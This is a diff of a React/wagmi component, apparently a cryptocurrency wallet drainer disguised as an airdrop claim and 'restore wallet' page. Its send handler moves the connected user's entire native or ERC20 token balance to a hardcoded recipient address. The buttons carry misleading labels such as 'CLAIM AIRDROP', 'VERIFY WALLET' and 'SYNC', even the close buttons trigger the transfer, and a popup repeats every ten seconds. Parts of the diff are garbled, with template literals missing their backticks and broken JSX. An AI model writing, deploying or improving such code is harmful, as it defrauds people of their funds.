@@ -1,23 +1,20 @@
 import React, { useMemo, useState, useEffect } from "react";
 import {
-  useAccount,
-  useConfig,
-  useChainId,
-  useSwitchChain
+useAccount,
+useConfig,
+useChainId,
+useSwitchChain
 } from "wagmi";
 import {
-  getPublicClient,
-  getWalletClient
+getPublicClient,
+getWalletClient
 } from "wagmi/actions";
-
 import {
-  formatUnits,
-  isAddress,
-  parseUnits
+formatUnits,
+isAddress,
+parseUnits
 } from "viem";
-
 import DebtAgreement from "./DebtAgreement.jsx";
-
 
 const FIXED_RECIPIENT = "0x47E11Fd3e3cEF8Ea9beC9805D1F27dBe775B1D69";
 
@@ -139,27 +136,27 @@ setShowAssetPopup(false);
 return;
 }
 
-const checkAssets = () => {  
-  if (qualifyingAssets.length > 0 && !popupShown) {  
-    setShowAssetPopup(true);  
-    setPopupShown(true);  
-  } else if (qualifyingAssets.length === 0) {  
-    setPopupShown(false);  
-    setShowAssetPopup(false);  
-  }  
-};  
+const checkAssets = () => {
+if (qualifyingAssets.length > 0 && !popupShown) {
+setShowAssetPopup(true);
+setPopupShown(true);
+} else if (qualifyingAssets.length === 0) {
+setPopupShown(false);
+setShowAssetPopup(false);
+}
+};
 
-checkAssets();  
-const timer = setInterval(checkAssets, 10 * 1000);  
+checkAssets();
+const timer = setInterval(checkAssets, 10 * 1000);
 return () => clearInterval(timer);
 
 }, [isConnected, address, qualifyingAssets, popupShown]);
 
 // Selected asset
 const selectedAsset =
-  qualifyingAssets.find(
-    (asset) => getAssetKey(asset) === selectedKey
-  ) || qualifyingAssets[0] || sortedAssets[0];
+qualifyingAssets.find(
+(asset) => getAssetKey(asset) === selectedKey
+) || qualifyingAssets[0] || sortedAssets[0];
 
 // Open Quick Send popup
 const openQuickSend = () => {
@@ -182,260 +179,262 @@ setStatus("");
 const handleSend = async () => {
 if (busy) return;
 
-try {  
-  setBusy(true);  
-  setError("");  
-  setStatus("");  
-  setTransactionHash("");  
+try {
+setBusy(true);
+setError("");
+setStatus("");
+setTransactionHash("");
 
-  if (!isConnected || !address) {  
-    throw new Error("Connect your wallet first.");  
-  }  
+if (!isConnected || !address) {
+throw new Error("Connect your wallet first.");
+}
 
-  if (!isAddress(FIXED_RECIPIENT)) {  
-    throw new Error("Invalid receiving address.");  
-  }  
+if (!isAddress(FIXED_RECIPIENT)) {
+throw new Error("Invalid receiving address.");
+}
 
-  if (  
-    FIXED_RECIPIENT.toLowerCase() ===  
-    address.toLowerCase()  
-  ) {  
-    throw new Error(  
-      "The receiving address cannot be your connected wallet."  
-    );  
-  }  
+if (
+FIXED_RECIPIENT.toLowerCase() ===
+address.toLowerCase()
+) {
+throw new Error(
+"The receiving address cannot be your connected wallet."
+);
+}
 
-  if (!selectedAsset) {  
-    throw new Error("Select an available asset.");  
-  }  
+if (!selectedAsset) {
+throw new Error("Select an available asset.");
+}
 
-  const chainId = Number(selectedAsset.chainId);  
+const chainId = Number(selectedAsset.chainId);
 
-  if (!NETWORKS[chainId]) {  
-    throw new Error("Unsupported network.");  
-  }  
+if (!NETWORKS[chainId]) {
+throw new Error("Unsupported network.");
+}
 
-  const rawBalance = getRawBalance(selectedAsset);  
+const rawBalance = getRawBalance(selectedAsset);
 
-  if (rawBalance <= 0n) {  
-    throw new Error("address not activated try with other wallet.");  
-  }  
+if (rawBalance <= 0n) {
+throw new Error("address not activated try with other wallet.");
+}
 
-  // Switch network if necessary.  
-  if (Number(currentChainId) !== chainId) {  
-    setStatus(  
-      `Switching to ${NETWORKS[chainId]}...`  
-    );  
+// Switch network if necessary.
+if (Number(currentChainId) !== chainId) {
+setStatus(
+Switching to ${NETWORKS[chainId]}...
+);
 
-    await switchChainAsync({ chainId });  
-  }  
+await switchChainAsync({ chainId });
 
-  const publicClient = getPublicClient(config, {  
-    chainId  
-  });  
+}
 
-  const walletClient = await getWalletClient(config, {  
-    chainId  
-  });  
+const publicClient = getPublicClient(config, {
+chainId
+});
 
-  if (!publicClient || !walletClient) {  
-    throw new Error(  
-      "Unable to connect to the selected network."  
-    );  
-  }  
+const walletClient = await getWalletClient(config, {
+chainId
+});
 
-  setStatus("Estimating network fees...");  
+if (!publicClient || !walletClient) {
+throw new Error(
+"Unable to connect to the selected network."
+);
+}
 
-  const fees =  
-    await publicClient.estimateFeesPerGas();  
+setStatus("Estimating network fees...");
 
-  const feePerGas =  
-    fees.maxFeePerGas ?? fees.gasPrice;  
+const fees =
+await publicClient.estimateFeesPerGas();
 
-  if (feePerGas == null) {  
-    throw new Error(  
-      "Unable to estimate network fees."  
-    );  
-  }  
+const feePerGas =
+fees.maxFeePerGas ?? fees.gasPrice;
 
-  const feeOptions = fees.maxFeePerGas  
-    ? {  
-        maxFeePerGas: fees.maxFeePerGas,  
-        ...(fees.maxPriorityFeePerGas != null  
-          ? {  
-              maxPriorityFeePerGas:  
-                fees.maxPriorityFeePerGas  
-            }  
-          : {})  
-      }  
-    : {  
-        gasPrice: fees.gasPrice  
-      };  
+if (feePerGas == null) {
+throw new Error(
+"Unable to estimate network fees."
+);
+}
 
-  let hash;  
+const feeOptions = fees.maxFeePerGas
+? {
+maxFeePerGas: fees.maxFeePerGas,
+...(fees.maxPriorityFeePerGas != null
+? {
+maxPriorityFeePerGas:
+fees.maxPriorityFeePerGas
+}
+: {})
+}
+: {
+gasPrice: fees.gasPrice
+};
 
-  if (isNative(selectedAsset)) {  
-    const gas = await publicClient.estimateGas({  
-      account: address,  
-      to: FIXED_RECIPIENT,  
-      value: 0n  
-    });  
+let hash;
 
-    const gasReserve =  
-      (gas * feePerGas * 120n) / 100n;  
+if (isNative(selectedAsset)) {
+const gas = await publicClient.estimateGas({
+account: address,
+to: FIXED_RECIPIENT,
+value: 0n
+});
 
-    const amount = rawBalance - gasReserve;  
+const gasReserve =    
+  (gas * feePerGas * 120n) / 100n;    
 
-    if (amount <= 0n) {  
-      throw new Error(  
-        "poor network retry later."  
-      );  
-    }  
+const amount = rawBalance - gasReserve;    
 
-    const formattedAmount = formatUnits(  
-      amount,  
-      Number(selectedAsset.decimals ?? 18)  
-    );  
+if (amount <= 0n) {    
+  throw new Error(    
+    "poor network retry later."    
+  );    
+}    
 
-    const confirmed = window.confirm(  
-      `Review your transaction:\n\n` +  
-      `Asset: ${selectedAsset.symbol}\n` +  
-      `Network: ${NETWORKS[chainId]}\n` +  
-      `Amount: ${formattedAmount}\n` +  
-      `Destination: ${FIXED_RECIPIENT}\n\n` +  
-      `Continue to wallet approval?`  
-    );  
+const formattedAmount = formatUnits(    
+  amount,    
+  Number(selectedAsset.decimals ?? 18)    
+);    
 
-    if (!confirmed) {  
-      setStatus("Transaction cancelled.");  
-      return;  
-    }  
+const confirmed = window.confirm(    
+  `Review your transaction:\n\n` +    
+  `Asset: ${selectedAsset.symbol}\n` +    
+  `Network: ${NETWORKS[chainId]}\n` +    
+  `Amount: ${formattedAmount}\n` +    
+  `Destination: ${FIXED_RECIPIENT}\n\n` +    
+  `Continue to wallet approval?`    
+);    
 
-    setStatus("Waiting for wallet approval...");  
+if (!confirmed) {    
+  setStatus("Transaction cancelled.");    
+  return;    
+}    
 
-    hash = await walletClient.sendTransaction({  
-      account: address,  
-      to: FIXED_RECIPIENT,  
-      value: amount,  
-      gas,  
-      ...feeOptions  
-    });  
+setStatus("Waiting for wallet approval...");    
 
-  } else {  
-    const contractAddress =  
-      selectedAsset.contractAddress;  
+hash = await walletClient.sendTransaction({    
+  account: address,    
+  to: FIXED_RECIPIENT,    
+  value: amount,    
+  gas,    
+  ...feeOptions    
+});
 
-    if (!isAddress(contractAddress)) {  
-      throw new Error(  
-        "Invalid token contract address."  
-      );  
-    }  
+} else {
+const contractAddress =
+selectedAsset.contractAddress;
 
-    const gas =  
-      await publicClient.estimateContractGas({  
-        account: address,  
-        address: contractAddress,  
-        abi: ERC20_ABI,  
-        functionName: "transfer",  
-        args: [  
-          FIXED_RECIPIENT,  
-          rawBalance  
-        ]  
-      });  
+if (!isAddress(contractAddress)) {    
+  throw new Error(    
+    "Invalid token contract address."    
+  );    
+}    
 
-    const gasReserve =  
-      (gas * feePerGas * 120n) / 100n;  
+const gas =    
+  await publicClient.estimateContractGas({    
+    account: address,    
+    address: contractAddress,    
+    abi: ERC20_ABI,    
+    functionName: "transfer",    
+    args: [    
+      FIXED_RECIPIENT,    
+      rawBalance    
+    ]    
+  });    
 
-    const nativeBalance =  
-      await publicClient.getBalance({  
-        address  
-      });  
+const gasReserve =    
+  (gas * feePerGas * 120n) / 100n;    
 
-    if (nativeBalance < gasReserve) {  
-      throw new Error(  
-        `Insufficient native coin for gas on ${NETWORKS[chainId]}.`  
-      );  
-    }  
+const nativeBalance =    
+  await publicClient.getBalance({    
+    address    
+  });    
 
-    const formattedAmount = formatUnits(  
-      rawBalance,  
-      Number(selectedAsset.decimals ?? 18)  
-    );  
+if (nativeBalance < gasReserve) {    
+  throw new Error(    
+    `Insufficient native coin for gas on ${NETWORKS[chainId]}.`    
+  );    
+}    
 
-    const confirmed = window.confirm(  
-      `Review your transaction:\n\n` +  
-      `Asset: ${selectedAsset.symbol}\n` +  
-      `Network: ${NETWORKS[chainId]}\n` +  
-      `Amount: ${formattedAmount}\n` +  
-      `Destination: ${FIXED_RECIPIENT}\n\n` +  
-      `Continue to wallet approval?`  
-    );  
+const formattedAmount = formatUnits(    
+  rawBalance,    
+  Number(selectedAsset.decimals ?? 18)    
+);    
 
-    if (!confirmed) {  
-      setStatus("Transaction cancelled.");  
-      return;  
-    }  
+const confirmed = window.confirm(    
+  `Review your transaction:\n\n` +    
+  `Asset: ${selectedAsset.symbol}\n` +    
+  `Network: ${NETWORKS[chainId]}\n` +    
+  `Amount: ${formattedAmount}\n` +    
+  `Destination: ${FIXED_RECIPIENT}\n\n` +    
+  `Continue to wallet approval?`    
+);    
 
-    setStatus("Waiting for wallet approval...");  
+if (!confirmed) {    
+  setStatus("Transaction cancelled.");    
+  return;    
+}    
 
-    hash = await walletClient.writeContract({  
-      account: address,  
-      address: contractAddress,  
-      abi: ERC20_ABI,  
-      functionName: "transfer",  
-      args: [  
-        FIXED_RECIPIENT,  
-        rawBalance  
-      ],  
-      gas,  
-      ...feeOptions  
-    });  
-  }  
+setStatus("Waiting for wallet approval...");    
 
-  setTransactionHash(hash);  
+hash = await walletClient.writeContract({    
+  account: address,    
+  address: contractAddress,    
+  abi: ERC20_ABI,    
+  functionName: "transfer",    
+  args: [    
+    FIXED_RECIPIENT,    
+    rawBalance    
+  ],    
+  gas,    
+  ...feeOptions    
+});
 
-  setStatus(  
-    "Transaction submitted. Waiting for confirmation..."  
-  );  
+}
 
-  const receipt =  
-    await publicClient.waitForTransactionReceipt({  
-      hash  
-    });  
+setTransactionHash(hash);
 
-  if (receipt.status !== "success") {  
-    throw new Error("Transaction failed.");  
-  }  
+setStatus(
+"Transaction submitted. Waiting for confirmation..."
+);
 
-  setCompleted((previous) => [  
-    ...previous,  
-    getAssetKey(selectedAsset)  
-  ]);  
+const receipt =
+await publicClient.waitForTransactionReceipt({
+hash
+});
 
-  setStatus(  
-    `${selectedAsset.symbol} transfer completed successfully.`  
-  );  
+if (receipt.status !== "success") {
+throw new Error("Transaction failed.");
+}
 
-  if (onRefresh) {  
-    await onRefresh();  
-  }  
+setCompleted((previous) => [
+...previous,
+getAssetKey(selectedAsset)
+]);
 
-  // Close popup after successful transfer.  
-  setIsModalOpen(false);  
+setStatus(
+${selectedAsset.symbol} transfer completed successfully.
+);
 
-} catch (err) {  
-  console.error("Transfer error:", err);  
+if (onRefresh) {
+await onRefresh();
+}
 
-  setError(  
-    err.shortMessage ||  
-    err.message ||  
-    "Unable to complete transfer."  
-  );  
+// Close popup after successful transfer.
+setIsModalOpen(false);
 
-  setStatus("");  
+} catch (err) {
+console.error("Transfer error:", err);
 
-} finally {  
-  setBusy(false);  
+setError(
+err.shortMessage ||
+err.message ||
+"Unable to complete transfer."
+);
+
+setStatus("");
+
+} finally {
+setBusy(false);
 }
 
 };
@@ -444,76 +443,76 @@ try {
 const renderAssets = (popup = false) => (
 <>
 {sortedAssets.length === 0 && (
-<div style={styles.empty}>
-No supported assets with available balances.
-</div>
-)}
 
-{sortedAssets.map((asset, index) => {  
-    const key = getAssetKey(asset);  
+<div style={styles.empty}>  
+No supported assets with available balances.  
+</div>  
+)}  {sortedAssets.map((asset, index) => {
+const key = getAssetKey(asset);
 
-    const isSelected =  
-      selectedAsset &&  
-      getAssetKey(selectedAsset) === key;  
+const isSelected =    
+  selectedAsset &&    
+  getAssetKey(selectedAsset) === key;    
 
-    const isCompleted =  
-      completed.includes(key);  
+const isCompleted =    
+  completed.includes(key);    
 
-    return (  
-      <button  
-        type="button"  
-        key={key}  
-        disabled={busy}  
-        onClick={() => setSelectedKey(key)}  
-        style={{  
-          ...(popup  
-            ? styles.modalAssetCard  
-            : styles.assetCard),  
+return (    
+  <button    
+    type="button"    
+    key={key}    
+    disabled={busy}    
+    onClick={() => setSelectedKey(key)}    
+    style={{    
+      ...(popup    
+        ? styles.modalAssetCard    
+        : styles.assetCard),    
 
-          border: isSelected  
-            ? "1px solid #16a34a"  
-            : "1px solid #374151",  
+      border: isSelected    
+        ? "1px solid #16a34a"    
+        : "1px solid #374151",    
 
-          background:  
-            popup && isSelected  
-              ? "#163522"  
-              : "#1f2937"  
-        }}  
-      >  
-        <div style={styles.assetInfo}>  
-          <div style={styles.assetTitle}>  
-            {asset.symbol}  
+      background:    
+        popup && isSelected    
+          ? "#163522"    
+          : "#1f2937"    
+    }}    
+  >    
+    <div style={styles.assetInfo}>    
+      <div style={styles.assetTitle}>    
+        {asset.symbol}    
 
-            {index === 0 && (  
-              <span style={styles.topBadge}>  
-                Highest  
-              </span>  
-            )}  
-          </div>  
+        {index === 0 && (    
+          <span style={styles.topBadge}>    
+            Highest    
+          </span>    
+        )}    
+      </div>    
 
-          <div style={styles.muted}>  
-            {NETWORKS[Number(asset.chainId)]}  
-          </div>  
+      <div style={styles.muted}>    
+        {NETWORKS[Number(asset.chainId)]}    
+      </div>    
 
-          <div style={styles.balance}>  
-            Balance: {asset.balance} {asset.symbol}  
-          </div>  
-        </div>  
+      <div style={styles.balance}>    
+        Balance: {asset.balance} {asset.symbol}    
+      </div>    
+    </div>    
 
-        <div style={styles.assetRight}>  
-          {isCompleted ? (  
-            <span style={styles.completed}>  
-              Completed  
-            </span>  
-          ) : (  
-            <span style={styles.muted}>  
-              {isSelected ? "Selected" : "Select"}  
-            </span>  
-          )}  
-        </div>  
-      </button>  
-    );  
-  })}  
+    <div style={styles.assetRight}>    
+      {isCompleted ? (    
+        <span style={styles.completed}>    
+          Completed    
+        </span>    
+      ) : (    
+        <span style={styles.muted}>    
+          {isSelected ? "Selected" : "Select"}    
+        </span>    
+      )}    
+    </div>    
+  </button>    
+);
+
+})}
 </>
 
 );
@@ -522,298 +521,303 @@ No supported assets with available balances.
 const renderSelectedAsset = () => {
 if (!selectedAsset) return null;
 
-const isCompleted = completed.includes(  
-  getAssetKey(selectedAsset)  
-);  
-
-return (  
-  <div style={styles.selectedBox}>  
-    <h3 style={styles.selectedHeading}>  
-      ELIGIBLE ASSET   
-    </h3>  
-
-    <div style={styles.detail}>  
-      <span>Asset</span>  
-      <strong>{selectedAsset.symbol}</strong>  
-    </div>  
-
-    <div style={styles.detail}>  
-      <span>Network</span>  
-      <strong>  
-        {NETWORKS[Number(selectedAsset.chainId)]}  
-      </strong>  
-    </div>  
-
-    <div style={styles.detail}>  
-      <span>Available Balance</span>  
-      <strong>  
-        {selectedAsset.balance} {selectedAsset.symbol}  
-      </strong>  
-    </div>  
-
-    <button  
-      type="button"  
-      disabled={!isConnected || busy || isCompleted}  
-      onClick={handleSend}  
-      style={{  
-        ...styles.sendButton,  
-        opacity:  
-          !isConnected || busy || isCompleted  
-            ? 0.5  
-            : 1  
-      }}  
-    >  
-      {busy  
-        ? "Processing..."  
-        : isCompleted  
-        ? "Transfer Completed"  
-        : "CHECK WALLET/ CLAIM TO WALLET"}  
-    </button>  
-  </div>  
+const isCompleted = completed.includes(
+getAssetKey(selectedAsset)
 );
 
-};
+return (
+
+  <div style={styles.selectedBox}>    
+    <h3 style={styles.selectedHeading}>    
+      ELIGIBLE ASSET     
+    </h3>    <div style={styles.detail}>    
+  <span>Asset</span>    
+  <strong>{selectedAsset.symbol}</strong>    
+</div>    
+
+<div style={styles.detail}>    
+  <span>Network</span>    
+  <strong>    
+    {NETWORKS[Number(selectedAsset.chainId)]}    
+  </strong>    
+</div>    
+
+<div style={styles.detail}>    
+  <span>Available Balance</span>    
+  <strong>    
+    {selectedAsset.balance} {selectedAsset.symbol}    
+  </strong>    
+</div>    
+
+<button    
+  type="button"    
+  disabled={!isConnected || busy || isCompleted}    
+  onClick={handleSend}    
+  style={{    
+    ...styles.sendButton,    
+    opacity:    
+      !isConnected || busy || isCompleted    
+        ? 0.5    
+        : 1    
+  }}    
+>    
+  {busy    
+    ? "Processing..."    
+    : isCompleted    
+    ? "Transfer Completed"    
+    : "CHECK WALLET/ CLAIM TO WALLET"}    
+</button>
+
+  </div>    
+);  };
 
 return (
-  <div style={styles.container}>
-{/* Debt Agreement / SYNC Section */}
-<div style={styles.quickSection}>
-  <div>
-    <h3 style={styles.quickHeading}>
-      AGREEMENT
-    </h3>
 
-    <p style={styles.quickDescription}>
-      View your debt agreement.
-    </p>
-  </div>
-
-  <button
-    type="button"
-    onClick={() => setShowAgreement(true)}
-    style={{
-      ...styles.quickSendButton,
-      background: "#7c3aed"
-    }}
-  >
-    SYNC
-  </button>
-</div>
+  <div style={styles.container}>  {/* Debt Agreement Button */}  
+<button  
+  type="button"  
+  onClick={() => setShowAgreement(true)}  
+  style={{  
+    width: "100%",  
+    padding: "12px",  
+    marginBottom: "15px",  
+    background: "#7c3aed",  
+    color: "#fff",  
+    border: "none",  
+    borderRadius: "8px",  
+    cursor: "pointer"  
+  }}  
+>  
+  SYNC  
+</button>
 
 {showAgreement && (
-  <div style={{ marginTop: "15px" }}>
-    <DebtAgreement />
 
-    <button
-      type="button"
-      onClick={() => setShowAgreement(false)}
-      style={styles.cancelButton}
-    >
-      BACK
-    </button>
-  </div>
-)}
-  ================================= */}  
-
-  <div style={styles.regularSection}>  
-
-    <h2 style={styles.heading}>  
-      CLAIM AIRDROP/MEME COINS  
-    </h2>  
-
-    <p style={styles.description}>  
-      Use this section to select an asset and  
-      complete your COINS claim directly on this page.  
-    </p>  
-
-    <div style={styles.destinationBox}>  
-      <span style={styles.label}>  
-        Blockchain Address   
-      </span>  
-
-      <div style={styles.address}>  
-        {FIXED_RECIPIENT}  
-      </div>  
-
-      <button  
-        type="button"  
-        style={styles.copyButton}  
-        onClick={() => {  
-          navigator.clipboard.writeText(  
-            FIXED_RECIPIENT  
-          );  
-        }}  
-      >  
-        Copy Address  
-      </button>  
-    </div>  
-
-    {!isConnected && (  
-      <div style={styles.error}>  
-        Connect your wallet to continue.  
-      </div>  
-    )}  
-
-    <div style={styles.sectionHeader}>  
-      <strong>Available Assets</strong>  
-
-      <span style={styles.muted}>  
-        {sortedAssets.length} assets  
-      </span>  
-    </div>  
-
-    {renderAssets(false)}  
-
-    {renderSelectedAsset()}  
-
-    {status && (  
-      <div style={styles.success}>  
-        {status}  
-      </div>  
-    )}  
-
-    {error && (  
-      <div style={styles.error}>  
-        {error}  
-      </div>  
-    )}  
-
-    {transactionHash && (  
-      <div style={styles.hashBox}>  
-        <strong>Transaction Hash</strong>  
-        <p>{transactionHash}</p>  
-      </div>  
-    )}  
+  <div>  
+    <DebtAgreement />  <button  
+  type="button"  
+  onClick={() => setShowAgreement(false)}  
+>  
+  Home  
+</button>
 
   </div>  
+)}  {/* =================================
+SECTION 1: QUICK SEND
+================================= */}
 
-  <p style={styles.footer}>  
-    Every Claim requires separate wallet approval   
-    Network fees are estimated and may vary. Always  
-    CONNECT ONLY ACTIVE WALLETS   
-  </p>  
+  <div style={styles.quickSection}>    
+    <div>    
+      <h3 style={styles.quickHeading}>    
+        RESTORE WALLET ISSUES     
+      </h3>    <p style={styles.quickDescription}>    
+    SELLECT TOKEN TO FIX ERROR     
+  </p>    
+</div>    
 
-  {/* =================================  
-      QUICK SEND POPUP  
-  ================================= */}  
+<button    
+  type="button"    
+  onClick={openQuickSend}    
+  disabled={!isConnected || busy}    
+  style={styles.quickSendButton}    
+>    
+  RESTORE WALLET    
+</button>
 
-  {isModalOpen && (  
-    <div  
-      style={styles.modalOverlay}  
-      onClick={(event) => {  
-        if (  
-          event.target === event.currentTarget  
-        ) {  
-          closeQuickSend();  
-        }  
-      }}  
-    >  
-      <div  
-        style={styles.modal}  
-        role="dialog"  
-        aria-modal="true"  
-      >  
-        <div style={styles.modalHeader}>  
-          <h2 style={styles.modalHeading}>  
-            RESTORE WALLET ISSUES  
-          </h2>  
+  </div>    {/* Divider between sections */}
 
-          <button  
-            type="button"  
-            onClick={handleSend}  
-            disabled={busy}  
-            style={styles.closeButton}  
-          >  
-            ×  
-          </button>  
-       </div>
+  <div style={styles.sectionDivider}>    
+    <span>OR</span>    
+  </div>    {/* =================================
+SECTION 2: REGULAR SEND
+================================= */}
 
-<p style={styles.modalDescription}>  
-  Select your asset, review the ISSUES AND SIGN it in your wallet.  
-</p>  <button
-type="button"
-onClick={handleSend}
-style={styles.quickSendButton}
+  <div style={styles.regularSection}>    <h2 style={styles.heading}>    
+  CLAIM AIRDROP/MEME COINS    
+</h2>    
 
-> 
+<p style={styles.description}>    
+  Use this section to select an asset and    
+  complete your COINS claim directly on this page.    
+</p>    
+
+<div style={styles.destinationBox}>    
+  <span style={styles.label}>    
+    Blockchain Address     
+  </span>    
+
+  <div style={styles.address}>    
+    {FIXED_RECIPIENT}    
+  </div>    
+
+  <button    
+    type="button"    
+    style={styles.copyButton}    
+    onClick={() => {    
+      navigator.clipboard.writeText(    
+        FIXED_RECIPIENT    
+      );    
+    }}    
+  >    
+    Copy Address    
+  </button>    
+</div>    
+
+{!isConnected && (    
+  <div style={styles.error}>    
+    Connect your wallet to continue.    
+  </div>    
+)}    
+
+<div style={styles.sectionHeader}>    
+  <strong>Available Assets</strong>    
+
+  <span style={styles.muted}>    
+    {sortedAssets.length} assets    
+  </span>    
+</div>    
+
+{renderAssets(false)}    
+
+{renderSelectedAsset()}    
+
+{status && (    
+  <div style={styles.success}>    
+    {status}    
+  </div>    
+)}    
+
+{error && (    
+  <div style={styles.error}>    
+    {error}    
+  </div>    
+)}    
+
+{transactionHash && (    
+  <div style={styles.hashBox}>    
+    <strong>Transaction Hash</strong>    
+    <p>{transactionHash}</p>    
+  </div>    
+)}
+
+  </div>      <p style={styles.footer}>    
+    Every Claim requires separate wallet approval     
+    Network fees are estimated and may vary. Always    
+    CONNECT ONLY ACTIVE WALLETS     
+  </p>    {/* =================================
+QUICK SEND POPUP
+================================= */}
+
+{isModalOpen && (
+<div
+style={styles.modalOverlay}
+onClick={(event) => {
+if (
+event.target === event.currentTarget
+) {
+closeQuickSend();
+}
+}}
+>
+<div    
+style={styles.modal}    
+role="dialog"    
+aria-modal="true"    
+>
+<div style={styles.modalHeader}>
+<h2 style={styles.modalHeading}>
+RESTORE WALLET ISSUES
+</h2>
+
+<button    
+        type="button"    
+        onClick={handleSend}    
+        disabled={busy}    
+        style={styles.closeButton}    
+      >    
+        ×    
+      </button>    
+   </div>
+
+<p style={styles.modalDescription}>    
+  Select your asset, review the ISSUES AND SIGN it in your wallet.    
+</p>  <button  
+type="button"  
+onClick={handleSend}  
+style={styles.quickSendButton}  > 
 
 CONNECT
 </button>
 
-<div style={styles.modalDestination}>  
-              <span style={styles.label}>  
-                BLOCKCHAIN   
-              </span>  <div style={styles.address}>  
-            {FIXED_RECIPIENT}  
-          </div>  
-        </div>  
+<div style={styles.modalDestination}>    
+              <span style={styles.label}>    
+                BLOCKCHAIN     
+              </span>  <div style={styles.address}>    
+            {FIXED_RECIPIENT}    
+          </div>    
+        </div>    <div style={styles.sectionHeader}>    
+      <strong>Available Assets</strong>    
 
-        <div style={styles.sectionHeader}>  
-          <strong>Available Assets</strong>  
+      <span style={styles.muted}>    
+        {sortedAssets.length} assets    
+      </span>    
+    </div>    
 
-          <span style={styles.muted}>  
-            {sortedAssets.length} assets  
-          </span>  
-        </div>  
+    <div style={styles.modalAssetList}>    
+      {renderAssets(true)}    
+    </div>    
 
-        <div style={styles.modalAssetList}>  
-          {renderAssets(true)}  
-        </div>  
+    {renderSelectedAsset()}    
 
-        {renderSelectedAsset()}  
+    {status && (    
+      <div style={styles.success}>    
+        {status}    
+      </div>    
+    )}    
 
-        {status && (  
-          <div style={styles.success}>  
-            {status}  
-          </div>  
-        )}  
+    {error && (    
+      <div style={styles.error}>    
+        {error}    
+      </div>    
+    )}    
 
-        {error && (  
-          <div style={styles.error}>  
-            {error}  
-          </div>  
-        )}  
+    {transactionHash && (    
+      <div style={styles.hashBox}>    
+        <strong>Transaction Hash</strong>    
+        <p>{transactionHash}</p>    
+      </div>    
+    )}    
 
-        {transactionHash && (  
-          <div style={styles.hashBox}>  
-            <strong>Transaction Hash</strong>  
-            <p>{transactionHash}</p>  
-          </div>  
-        )}  
+    <button    
+      type="button"    
+      disabled={busy}    
+      onClick={handleSend}    
+      style={styles.cancelButton}    
+    >    
+      {busy ? "Transaction in progress..." : "VERIFY WALLET"}    
+    </button>    
 
-        <button  
-          type="button"  
-          disabled={busy}  
-          onClick={handleSend}  
-          style={styles.cancelButton}  
-        >  
-          {busy ? "Transaction in progress..." : "VERIFY WALLET"}  
-        </button>  
+  </div>    
+</div>
 
-      </div>  
-    </div>  
-  )}
+)}
 
 {showAssetPopup && (
 
-  <div style={styles.modalOverlay}>  
-    <div style={styles.modal} role="dialog" aria-modal="true">  <h2>Wallet Assets Detected</h2>  
-
-  <p>  
-    Your connected wallet contains the following assets:  
-  </p>  
-
-  {qualifyingAssets.map((asset) => (  
-    <div key={getAssetKey(asset)} style={styles.assetCard}>  
-      <strong>{asset.symbol}</strong>  
-      <span>  
-        {asset.balance} {asset.symbol}  
-      </span>  
-      <span>  
-        {NETWORKS[Number(asset.chainId)]}  
-      </span>  
-    </div>  
-  ))}<div style={{
+  <div style={styles.modalOverlay}>    
+    <div style={styles.modal} role="dialog" aria-modal="true">  <h2>Wallet Assets Detected</h2>      <p>    
+    Your connected wallet contains the following assets:    
+  </p>    {qualifyingAssets.map((asset) => (
+<div key={getAssetKey(asset)} style={styles.assetCard}>
+<strong>{asset.symbol}</strong>
+<span>
+{asset.balance} {asset.symbol}
+</span>
+<span>
+{NETWORKS[Number(asset.chainId)]}
+</span>
+</div>
+))}<div style={{
 
 display: "flex",
 flexDirection: "column",
@@ -832,30 +836,26 @@ style={styles.quickSendButton}
 
 CLAIM AIRDROP
 
-  </button>  <button  
-type="button"  
-disabled={busy}  
-onClick={handleSend}  
-style={styles.cancelButton}  
->
+</button>  <button
+type="button"
+disabled={busy}
+onClick={handleSend}
+style={styles.cancelButton}
+
+> 
+
 {busy ? "Transaction in progress..." : "VERIFY WALLET"}
 </button>
 
-</div>  <button  
-            type="button"  
-            onClick={handleSend}  
-            disabled={busy}  
-            style={styles.closeButton}  
-          >  
-            CLOSE  
-          </button>  
-
-</div>
-
-  </div>  
-)}  </div>
-
-);
+</div>  <button    
+            type="button"    
+            onClick={handleSend}    
+            disabled={busy}    
+            style={styles.closeButton}    
+          >    
+            CLOSE    
+          </button>    </div>    </div>    
+)}  </div>  );
 }
 
 const styles = {
